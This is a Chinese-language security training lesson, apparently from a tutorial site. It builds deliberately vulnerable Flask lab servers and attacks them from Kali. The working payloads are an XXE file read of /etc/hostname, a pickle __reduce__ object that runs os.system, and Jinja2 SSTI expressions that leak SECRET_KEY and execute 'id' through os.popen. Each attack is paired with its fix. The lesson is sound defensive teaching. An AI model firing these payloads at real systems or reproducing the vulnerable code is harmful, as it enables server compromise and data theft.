@@ -1,0 +1,854 @@
+第28课：XXE、反序列化与模板注入漏洞
+本课内容：
+1. XXE（XML 外部实体注入）
+2. 反序列化漏洞（Python Pickle RCE）
+3. SSTI（服务器端模板注入）
+4. 三类漏洞的真实攻击过程与修复方法
+5. Kali 实战、curl 请求、漏洞验证
+本课的教学目标：
+
+不只是让你知道 {{7*7}} 能返回 49，而是让你真正理解：攻击者控制的输入是怎样进入服务器、怎样触发漏洞、最终怎样造成文件读取、服务器命令执行或者敏感信息泄露。
+
+ Share
+一、先理解三类漏洞的区别
+这三个漏洞虽然原理不同，但有一个共同点：
+
+服务器错误地信任了用户提交的数据，并且让这些数据触发了不应该触发的操作。
+漏洞	根本原因	可能造成的危害
+XXE	XML 解析器允许外部实体	读取服务器文件、访问内部资源
+反序列化	对不可信数据直接反序列化	服务器命令执行
+SSTI	用户输入被当成模板代码执行	信息泄露、服务器命令执行
+
+我们先看三个实际场景。
+场景1：XXE 文件读取
+攻击者提交恶意 XML
+服务器解析 XML
+
+结果：服务器可能读取攻击者指定的本地文件。
+
+场景2：反序列化命令执行
+攻击者提交恶意序列化对象
+服务器反序列化
+
+结果：反序列化过程中可能执行服务器命令。
+
+场景3：SSTI 模板注入
+攻击者提交模板表达式
+服务器模板引擎执行
+
+结果：可能泄露配置信息，甚至执行服务器命令。
+
+二、XXE：XML 外部实体注入
+2.1 什么是 XML？
+XML 是一种用于存储和传输结构化数据的标记语言。
+
+例如，一个用户注册系统可能接收这样的 XML：
+<?xml version="1.0" encoding="UTF-8"?>
+<user>
+    <username>admin</username>
+    <email>admin@example.com</email>
+    <role>user</role>
+</user>
+
+
+服务器接收到 XML 后，会使用 XML 解析器读取里面的内容。
+
+Python、PHP、Java、.NET 等语言都可以处理 XML。
+
+正常情况下，服务器读取的是：
+- username：用户名
+- email：邮箱
+- role：用户角色
+但是 XML 还有一个功能叫做 DTD（文档类型定义）。
+
+DTD 可以定义 XML 中的实体。
+
+例如：
+<?xml version="1.0"?>
+<!DOCTYPE user [
+    <!ENTITY username "admin">
+]>
+<user>
+    <name>&username;</name>
+</user>
+
+
+这里：
+<!ENTITY username "admin">
+
+
+定义了一个名为 username 的实体。
+
+当 XML 解析器遇到：
+&username;
+
+
+就会将它替换成：
+admin
+
+
+这本身是正常功能。
+
+问题出在外部实体。
+2.2 什么是外部实体？
+XML 可以定义一个实体，让它指向服务器上的文件。
+
+例如：
+<!DOCTYPE user [
+    <!ENTITY xxe SYSTEM "file:///etc/hostname">
+]>
+
+
+这里最关键的是：
+SYSTEM "file:///etc/hostname"
+
+
+含义是告诉 XML 解析器：
+
+读取服务器本地的 /etc/hostname 文件。
+
+如果服务器允许解析外部实体，那么：
+&xxe;
+
+
+就可能被替换成服务器文件的实际内容。
+
+这就是 XXE 漏洞的核心。
+2.3 实战：利用 XXE 读取服务器文件
+我们使用你的 Kali、Ubuntu 靶机环境。
+实验拓扑
+
+??
+
+
+
+???
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+Use two fingers to move the map
+Use ctrl + scroll to zoom the map
+
+
+
+
+
+Kali LinuxCorporate office已关闭
+
+
+Ubuntu 靶机
+
+
+
+
+
+
+
+
+
+
+
+机器	IP	用途
+Kali	192.168.79.20	测试端
+Ubuntu	192.168.79.22	漏洞服务器
+端口	5000	本课实验 Web 服务
+
+
+这里我们自己搭建一个存在 XXE 漏洞的 Python Web 服务，不依赖 DVWA 的其他模块。
+
+第一步：在 Ubuntu 靶机安装依赖
+
+在 Ubuntu（192.168.79.22）执行：
+sudo apt update
+sudo apt install python3 python3-flask python3-lxml -y
+
+
+第二步：创建漏洞程序
+mkdir -p ~/xxe-lab
+cd ~/xxe-lab
+nano app.py
+
+
+写入以下完整代码：
+from flask import Flask, requestfrom lxml import etreeapp = Flask(__name__)@app.route("/xxe", methods=["POST"])def xxe():    xml_data = request.data    # 故意开启外部实体解析，模拟存在漏洞的服务器    parser = etree.XMLParser(        resolve_entities=True,        load_dtd=True    )    try:        root = etree.fromstring(xml_data, parser)        return "解析结果：" + str(root.text)    except Exception as e:        return "XML解析失败：" + str(e), 400if __name__ == "__main__":    app.run(host="0.0.0.0", port=5000)
+
+
+
+注意这两个参数：
+resolve_entities=Trueload_dtd=True
+
+
+
+它们允许解析器处理实体和 DTD。
+
+在真实业务中，如果解析不可信 XML 时启用了不必要的外部实体解析能力，就可能产生 XXE。
+
+第三步：启动服务器
+cd ~/xxe-lab
+python3 app.py
+
+
+预期看到：
+Running on http://127.0.0.1:5000
+Running on http://192.168.79.22:5000
+
+
+如果无法从 Kali 访问，检查 Ubuntu 防火墙和网络连通性。
+
+第四步：在 Kali 创建恶意 XML
+nano xxe.xml
+
+
+写入：
+<?xml version="1.0"?>
+<!DOCTYPE user [
+    <!ENTITY xxe SYSTEM "file:///etc/hostname">
+]>
+<user>&xxe;</user>
+
+
+这里逐行解释：
+内容	作用
+DOCTYPE	定义文档类型
+ENTITY xxe	定义名为 xxe 的实体
+SYSTEM	指定外部资源
+file:///etc/hostname	指向服务器本地文件
+&xxe;	使用实体，触发解析
+
+第五步：发送攻击请求
+
+在 Kali 执行：
+curl -i -X POST \
+-H "Content-Type: application/xml" \
+--data-binary @xxe.xml \
+http://192.168.79.22:5000/xxe
+
+
+如果漏洞成功，可能返回：
+HTTP/1.1 200 OK
+
+解析结果：ubuntu16-04
+
+
+这里的 ubuntu16-04 是示例，实际内容取决于你的 Ubuntu 主机名。
+实验成功的判断标准
+服务器返回的不是你在 Kali 上的主机名，而是 Ubuntu 靶机 /etc/hostname 的内容。
+
+这说明：
+1. Kali 发送了恶意 XML。
+2. Ubuntu 收到了 XML。
+3. Ubuntu 的 XML 解析器解析了外部实体。
+4. Ubuntu 读取了自己的本地文件。
+5. 文件内容通过 HTTP 响应返回给 Kali。
+这才是真正的 XXE 文件读取。
+2.4 XXE 还能造成什么危害？
+除了读取 /etc/hostname，在真实环境中还可能涉及：
+- 读取应用程序配置文件。
+- 泄露数据库连接信息。
+- 泄露程序中的密钥和凭据。
+- 访问服务器能够访问的内部 HTTP 服务。
+- 在特定环境中造成 SSRF。
+例如，服务器可能能访问一个只允许内网访问的管理服务。
+
+攻击者通过 XXE 让服务器发起请求，就可能绕过外部网络访问限制。
+
+不过，XXE 并不意味着一定能读取任意文件。还要看解析器权限、文件权限、网络策略和运行环境。
+2.5 如何修复 XXE？
+原则：处理不可信 XML 时，禁止不必要的 DTD 和外部实体解析。
+
+将之前的解析器修改为：
+parser = etree.XMLParser(    resolve_entities=False,    load_dtd=False,    no_network=True)
+
+
+
+同时根据业务需要拒绝包含 DTD 的输入。
+
+注意：不同 XML 库的安全配置方式不同，不能简单地把这段配置复制到所有语言和解析器中。
+
+三、反序列化漏洞：Python Pickle RCE
+这是本课最值得理解的一部分。
+3.1 什么是序列化和反序列化？
+假设你的 Python 程序有一个字典：
+user = {    "username": "admin",    "role": "user"}
+
+
+
+但是程序需要把这个对象保存到文件，或者通过网络发送。
+
+这时就可以把 Python 对象转换成字节数据。
+
+这个过程叫做：
+
+序列化（Serialization）
+
+反过来，把字节数据还原为 Python 对象：
+
+反序列化（Deserialization）
+
+就是反序列化。
+Python 字典对象
+
+{"username": "admin"}
+
+pickle.dumps()
+
+序列化数据
+
+字节流 / 文件 / 网络数据
+
+pickle.loads()
+
+还原 Python 对象
+
+
+Python 的 Pickle 模块可以完成这项工作。
+
+例如：
+import pickleuser = {    "username": "admin",    "role": "user"}data = pickle.dumps(user)print(data)new_user = pickle.loads(data)print(new_user)
+
+
+
+这段代码正常情况下没有问题。
+
+真正的漏洞在于：pickle.loads() 不只是还原数据，它还可能执行反序列化对象中定义的函数调用。
+3.2 为什么反序列化可以执行代码？
+先理解 Python 的一个特殊方法：
+__reduce__()
+
+
+
+Pickle 在序列化自定义对象时，可以使用 __reduce__() 获得重建对象所需的信息。
+
+它可以返回：
+(函数, 参数元组)
+
+
+
+反序列化时，Pickle 可能调用这个函数，并传入相应参数。
+
+看一个真实的危险示例。
+
+第一步：创建攻击者构造的对象
+
+在 Kali 创建：
+mkdir -p ~/deserialize-lab
+cd ~/deserialize-lab
+nano payload.py
+
+
+写入：
+import pickleimport osimport base64class Evil:    def __reduce__(self):        return (            os.system,            ("id > /tmp/pickle_rce_identity",)        )# 构造恶意序列化数据payload = pickle.dumps(Evil())# 转换成 Base64，方便通过 HTTP 传输encoded = base64.b64encode(payload).decode()print(encoded)
+
+
+
+执行：
+python3 payload.py
+
+
+会输出一串 Base64 字符串。
+
+先别急着运行服务器端的反序列化，我们分析一下。
+
+第二步：搞清楚危险代码到底在哪里
+
+最关键的是：
+def __reduce__(self):    return (        os.system,        ("id > /tmp/pickle_rce_identity",)    )
+
+
+
+这里返回的是：
+(    os.system,    ("id > /tmp/pickle_rce_identity",))
+
+
+
+它告诉 Pickle：
+
+反序列化重建对象时，调用：
+os.system("id > /tmp/pickle_rce_identity")
+
+
+
+注意：
+
+payload.py 中的 pickle.dumps(Evil()) 并不会执行这个命令。
+
+真正触发命令的是接收方执行 pickle.loads() 的时候。
+
+这就是为什么攻击者不需要直接向服务器发送 Python 源代码，也可能让服务器执行命令。
+
+第三步：创建存在漏洞的服务器
+
+在 Ubuntu 靶机创建：
+mkdir -p ~/pickle-lab
+cd ~/pickle-lab
+nano app.py
+
+
+写入：
+from flask import Flask, request, jsonifyimport pickleimport base64app = Flask(__name__)@app.route("/deserialize", methods=["POST"])def deserialize():    data = request.json.get("data")    try:        raw = base64.b64decode(data)        # 危险操作：反序列化不可信数据        obj = pickle.loads(raw)        return jsonify({            "status": "success",            "message": "对象反序列化成功"        })    except Exception as e:        return jsonify({            "status": "error",            "message": str(e)        }), 400if __name__ == "__main__":    app.run(host="0.0.0.0", port=5001)
+
+
+
+启动：
+python3 app.py
+
+
+第四步：将恶意数据发送给服务器
+
+先在 Kali 执行：
+python3 payload.py
+
+
+复制生成的 Base64 字符串。
+
+然后在 Kali 执行下面命令，将 这里替换成生成的Base64字符串 替换成实际输出：
+curl -X POST \
+-H "Content-Type: application/json" \
+-d '{"data":"这里替换成生成的Base64字符串"}' \
+http://192.168.79.22:5001/deserialize
+
+
+服务器返回：
+{
+  "status": "success",
+  "message": "对象反序列化成功"
+}
+
+
+第五步：验证命令是否真的在服务器执行
+
+在 Ubuntu 靶机执行：
+cat /tmp/pickle_rce_identity
+
+
+预期结果类似：
+uid=1000(dsadmin) gid=1000(dsadmin) groups=1000(dsadmin)
+
+
+具体用户名和 UID 以你的服务运行账户为准。
+实验成功的判断标准
+Ubuntu 上出现了 /tmp/pickle_rce_identity 文件，文件中包含服务器执行 id 的输出。
+
+这证明：
+- 命令不是在 Kali 执行的。
+- 命令不是在浏览器执行的。
+- 命令是在 Ubuntu 的 Flask 服务进程中执行的。
+- 命令权限取决于 Flask 服务运行账户。
+这就是 Python Pickle 反序列化导致远程代码执行（RCE）的完整过程。
+3.3 为什么 Base64 不能防止反序列化漏洞？
+你可能注意到我们使用了：
+base64.b64encode(payload)
+
+
+
+有人可能认为 Base64 编码后，数据就安全了。
+
+这是错误的。
+
+Base64 只是编码，不是加密，更不是安全校验。
+
+攻击者完全可以：
+1. 构造恶意 Pickle 对象。
+2. 使用 Base64 编码。
+3. 通过 HTTP 发送。
+4. 让服务器 Base64 解码。
+5. 触发危险的 pickle.loads()。
+因此，不能因为数据经过 Base64 编码，就认为它是可信数据。
+3.4 如何修复反序列化漏洞？
+最重要的原则：
+
+绝对不要对不可信用户输入使用 pickle.loads()。
+
+如果只是传输普通数据，可以改用 JSON。
+
+例如：
+import jsonuser = {    "username": "admin",    "role": "user"}data = json.dumps(user)new_user = json.loads(data)print(new_user)
+
+
+
+JSON 不会像 Pickle 一样通过普通数据反序列化触发任意 Python 函数调用。
+
+但仍然要检查：
+- 字段类型。
+- 数据长度。
+- 用户权限。
+- 业务逻辑。
+- 是否允许用户修改敏感字段。
+
+四、SSTI：服务器端模板注入
+4.1 什么是模板引擎？
+很多网站都需要动态生成 HTML 页面。
+
+例如：
+
+用户登录后，网站显示：
+欢迎回来，admin
+
+
+这里的 admin 可能来自数据库。
+
+如果网站使用 Python Flask，通常会使用 Jinja2 模板引擎。
+
+一个正常的模板可能是：
+<h1>欢迎回来，{{ username }}</h1>
+
+
+服务器传入：
+username = "admin"
+
+
+
+最后生成：
+<h1>欢迎回来，admin</h1>
+
+
+这里：
+{{ username }}
+
+
+就是模板表达式。
+
+模板引擎负责计算表达式，然后生成 HTML。
+4.2 SSTI 漏洞是怎么产生的？
+看两种写法。
+
+安全写法：
+from flask import render_template_string@app.route("/hello")def hello():    username = request.args.get("name", "")    return render_template_string(        "欢迎回来，{{ username }}",        username=username    )
+
+
+
+这里用户输入只是变量的值。
+
+即使用户提交：
+{{7*7}}
+
+
+模板也会把它作为普通字符串变量显示，不会再次将其解析成模板表达式。
+
+危险写法：
+@app.route("/hello")def hello():    username = request.args.get("name", "")    return render_template_string(        "欢迎回来，" + username    )
+
+
+
+这段代码有问题。
+
+因为它直接将用户输入拼接到模板源码中。
+
+攻击者提交：
+{{7*7}}
+
+
+服务器就可能将其识别成模板表达式。
+
+最终显示：
+欢迎回来，49
+
+
+这才是 SSTI。
+4.3 实战：Flask Jinja2 模板注入
+我们在 Ubuntu 靶机再创建一个实验服务。
+
+第一步：创建程序
+mkdir -p ~/ssti-lab
+cd ~/ssti-lab
+nano app.py
+
+
+写入：
+from flask import Flask, request, render_template_stringapp = Flask(__name__)app.config["SECRET_KEY"] = "lab-secret-key-2026"@app.route("/hello")def hello():    name = request.args.get("name", "")    # 故意将用户输入拼接到模板源码    template = "欢迎回来，" + name    return render_template_string(template)if __name__ == "__main__":    app.run(host="0.0.0.0", port=5002)
+
+
+
+启动：
+python3 app.py
+
+
+第二步：正常访问
+
+在 Kali 执行：
+curl "http://192.168.79.22:5002/hello?name=admin"
+
+
+返回：
+欢迎回来，admin
+
+
+这看起来没有任何问题。
+
+第三步：测试模板表达式
+curl -G \
+--data-urlencode "name={{7*7}}" \
+http://192.168.79.22:5002/hello
+
+
+返回：
+欢迎回来，49
+
+
+说明用户输入已经被当成模板代码执行。
+
+但是，注意：
+
+这一步只是确认存在 SSTI，并不意味着已经实现服务器命令执行。
+
+接下来我们验证真正的风险。
+4.4 SSTI 如何读取服务器敏感配置？
+Flask 将应用程序配置放在：
+app.config
+
+
+
+其中可能包括：
+- SECRET_KEY
+- 数据库连接配置
+- 第三方 API 密钥
+- 应用程序运行配置
+在这个实验程序中，我们故意设置了：
+app.config["SECRET_KEY"] = "lab-secret-key-2026"
+
+
+
+尝试提交：
+curl -G \
+--data-urlencode "name={{config['SECRET_KEY']}}" \
+http://192.168.79.22:5002/hello
+
+
+预期返回：
+欢迎回来，lab-secret-key-2026
+
+
+这说明攻击者不只是能让页面计算数学表达式，还可能读取服务器内部的应用配置。
+
+这就是实际业务中的安全风险。
+4.5 SSTI 如何导致服务器命令执行？
+在 Flask 默认使用的 Jinja2 环境中，某些内置对象可以访问 Python 对象的属性。
+
+例如：
+cycler.__init__.__globals__
+
+
+可以访问其初始化函数的全局变量。
+
+在常见的 Flask/Jinja2 配置中，可以进一步访问 Python 的 os 模块。
+
+在我们自己的实验服务器上，使用下面这个验证表达式：
+{{cycler.__init__.__globals__.os.popen('id').read()}}
+
+
+在 Kali 执行：
+curl -G \
+--data-urlencode "name={{cycler.__init__.__globals__.os.popen('id').read()}}" \
+http://192.168.79.22:5002/hello
+
+
+预期返回类似：
+欢迎回来，uid=1000(dsadmin) gid=1000(dsadmin) groups=1000(dsadmin)
+
+
+这一步的意义非常大：
+
+之前我们只是让服务器计算：
+7 * 7
+
+
+现在我们让服务器执行了：
+id
+
+
+并将命令执行结果返回给了 Kali。
+
+这就是 SSTI 导致远程代码执行的典型案例。
+
+注意：该表达式依赖 Jinja2 环境中的对象和属性访问能力，具体结果会受模板引擎版本及沙箱配置影响。
+4.6 如何修复 SSTI？
+核心就是：
+
+不要把用户输入当作模板源码。
+
+将之前危险的代码：
+template = "欢迎回来，" + namereturn render_template_string(template)
+
+
+
+修改为：
+return render_template_string(    "欢迎回来，{{ username }}",    username=name)
+
+
+
+这样用户提交：
+{{7*7}}
+
+
+页面会显示：
+欢迎回来，{{7*7}}
+
+
+而不是：
+欢迎回来，49
+
+
+用户输入只作为变量数据，不再作为模板代码执行。
+
+
+五、三种漏洞的对比与区别
+学完以后，最容易混淆的是：XXE、反序列化和 SSTI 都可能造成信息泄露或者服务器端代码执行，那么它们到底有什么不同？
+对比项目	XXE	反序列化	SSTI
+攻击入口	XML 数据	序列化数据	模板输入
+关键组件	XML 解析器	Pickle 等	Jinja2 等
+漏洞原因	外部实体解析不安全	信任不可信序列化数据	用户输入进入模板源码
+文件读取	可以	视执行能力而定	可以
+命令执行	通常不是直接能力	可以	可以
+常见修复	禁用外部实体	不反序列化不可信数据	输入与模板代码分离
+
+5.1 三种漏洞的关键代码
+以后看到下面这些代码，要特别警惕。
+
+XXE：
+etree.XMLParser(    resolve_entities=True,    load_dtd=True)
+
+
+
+反序列化：
+pickle.loads(user_data)
+
+
+
+SSTI：
+render_template_string(user_input)
+
+
+
+注意，这些代码是否真正存在漏洞，还要结合输入来源、运行环境和上下文判断。
+六、真实网站中如何发现这三类漏洞？
+这是白帽子实际工作中很重要的内容。
+
+不能只会搭建实验，还要知道真实网站中哪些功能可能存在问题。
+6.1 XXE 常见入口
+重点关注：
+- XML 数据接口。
+- SOAP Web Service。
+- SAML 身份认证接口。
+- 文件导入功能。
+- SVG 图片处理。
+- Office 文档解析。
+- 接收 XML 的 API。
+例如，Burp Suite 拦截到：
+POST /api/user/import HTTP/1.1
+Host: example.com
+Content-Type: application/xml
+
+<user>
+    <username>admin</username>
+</user>
+
+
+这里就值得进一步检查服务器使用的 XML 解析器是否允许外部实体。
+6.2 反序列化常见入口
+重点关注：
+- Python Pickle。
+- Java 原生序列化。
+- PHP 对象反序列化。
+- .NET BinaryFormatter。
+- 不安全的缓存对象恢复。
+- 用户可控的序列化 Cookie。
+- 接收对象数据的 API。
+例如，HTTP 请求中出现：
+POST /api/data HTTP/1.1
+Content-Type: application/octet-stream
+
+[二进制数据]
+
+
+或者 Cookie 中出现一段经过编码的对象数据。
+
+这些都值得进一步分析，但不能仅凭二进制数据或 Base64 就判断存在漏洞。
+6.3 SSTI 常见入口
+重点关注：
+- 在线邮件模板。
+- 用户自定义页面。
+- 网站公告模板。
+- 简历模板。
+- PDF 报告生成。
+- 发票生成。
+- 在线代码生成页面。
+- CMS 模板编辑功能。
+举个真实业务场景：
+
+假设一个网站允许用户自定义邮件内容：
+尊敬的 {{username}}：
+
+您的订单已经发货。
+
+
+如果网站使用模板引擎，并且正确地把 username 作为变量传递，这是正常功能。
+
+但如果网站直接把用户提交的整个邮件模板交给模板引擎执行，而没有限制其模板能力，就可能产生 SSTI。
+
+七、Burp Suite 如何辅助检测？
+第20课我们学过 Burp Suite，这里把之前的知识串起来。
+
+假设你在测试自己搭建的 SSTI 靶场。
+
+在 Burp Repeater 中发送：
+GET /hello?name=admin HTTP/1.1
+Host: 192.168.79.22:5002
+
+
+然后修改为：
+GET /hello?name={{7*7}} HTTP/1.1
+Host: 192.168.79.22:5002
+
+
+观察响应：
+欢迎回来，49
+
+
+说明模板表达式被执行。
+
+可以进一步检查：
+- 输入是否被当成模板源码。
+- 响应内容是否发生变化。
+- 不同模板表达式是否表现不同。
+- 是否能够访问不应该暴露的应用配置。
+- 是否存在不必要的模板对象访问能力。
+XXE 和反序列化也是类似的思路：先找到输入入口，再分析服务器如何处理数据。
+
+注意：测试真实网站必须获得授权。
+八、本课实验检查清单
+建议你把三个实验都实际完成，不要只看代码。
+第28课实战进度
+0/12
+
+
+
+[ ] 在 Ubuntu 安装 Flask 和 lxml
+[ ] 创建 XXE 漏洞服务器
+[ ] 从 Kali 读取 Ubuntu 的 /etc/hostname
+[ ] 修改 XML 解析器配置，验证修复
+[ ] 创建 Pickle 恶意序列化对象
+[ ] 从 Kali 发送 Base64 数据
+[ ] 在 Ubuntu 检查 /tmp/pickle_rce_identity
+[ ] 创建 Flask SSTI 漏洞服务器
+[ ] 使用 {{7*7}} 验证模板注入
+[ ] 读取实验服务器 SECRET_KEY
+[ ] 使用 id 命令验证 SSTI 命令执行
+[ ] 修改模板代码，验证修复
+重置进度
+九、本课总结
+这节课需要真正理解三个关键问题：
+1. XXE： 为什么 XML 解析器会读取服务器本地文件？因为不安全的外部实体解析让攻击者能够控制外部资源的引用。
+2. 反序列化： 为什么 pickle.loads() 能执行命令？因为 Pickle 重建对象时可能调用对象提供的函数及参数。
+3. SSTI： 为什么 {{7*7}} 会返回 49？因为服务器把攻击者输入当成模板源码交给模板引擎执行。
+这三种漏洞都可能进一步发展成严重的服务器安全问题，但它们的攻击原理完全不同。
